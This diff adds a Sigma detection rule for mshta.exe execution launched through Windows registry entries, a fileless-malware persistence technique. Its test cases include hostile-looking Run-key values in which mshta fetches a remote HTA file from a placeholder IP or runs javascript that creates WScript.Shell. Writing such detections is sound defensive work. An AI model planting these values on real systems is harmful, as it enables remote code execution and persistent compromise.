@@ -1,0 +1,42 @@
+# Converted to Sigma by rulelab from the query linked first under references.
+title: Windows Mshta Execution In Registry
+id: e13ceade-b673-4d34-adc4-4d9c01729753
+status: test
+description: The following analytic detects the execution of mshta.exe via registry entries to run malicious scripts. It leverages registry activity logs to identify entries containing "mshta," "javascript," "vbscript," or "WScript.Shell." This behavior is significant as it indicates potential fileless malware, such as Kovter, which uses encoded scripts in the registry to persist and execute without files. If confirmed malicious, this activity could allow attackers to maintain persistence, execute arbitrary code, and evade traditional file-based detection methods, posing a significant threat to system integrity and security.
+references:
+- https://github.com/splunk/security_content/blob/develop/detections/endpoint/windows_mshta_execution_in_registry.yml
+- https://redcanary.com/threat-detection-report/techniques/mshta/
+- https://learn.microsoft.com/en-us/microsoft-365/security/intelligence/fileless-threats?view=o365-worldwide
+author: Teoderick Contreras, Splunk
+date: 2022-10-14
+license: Apache-2.0
+tags:
+- attack.t1218.005
+logsource:
+  product: windows
+  category: registry_set
+detection:
+  selection:
+    Details|contains:
+    - mshta
+    - 'javascript:'
+    - 'vbscript:'
+    - WScript.Shell
+  filter_windows:
+    Details|re|i: ^(?:WScript\.Shell(?:\.1)?|@?C:\\Windows\\(?:System32|SysWOW64)\\mshta\.exe(?:,-?\d+| "%1" \{1E460BD7-[^"]*)?)$
+  filter_hostapps:
+    TargetObject|endswith: \Explorer\FileAssociation\HostApps
+  condition: selection and not filter_windows and not filter_hostapps
+level: high
+changed:
+  why: '''WScript.Shell'' and ''mshta'' are in Windows'' own entries, which repairs and regsvr32 write again.'
+  was: 26b7b5f91c83e7e8
+tests:
+  match:
+  - TargetObject: HKU\S-1-5-21-1-2-3-1001\Software\Microsoft\Windows\CurrentVersion\Run\x
+    Details: mshta.exe http://203.0.113.5/a.hta
+  - TargetObject: HKU\S-1-5-21-1-2-3-1001\Software\Microsoft\Windows\CurrentVersion\Run\x
+    Details: '"C:\Windows\System32\mshta.exe" "javascript:a=new ActiveXObject(''WScript.Shell'')"'
+  ignore:
+  - TargetObject: HKLM\SOFTWARE\Classes\WScript.Shell\CurVer\(Default)
+    Details: WScript.Shell.1
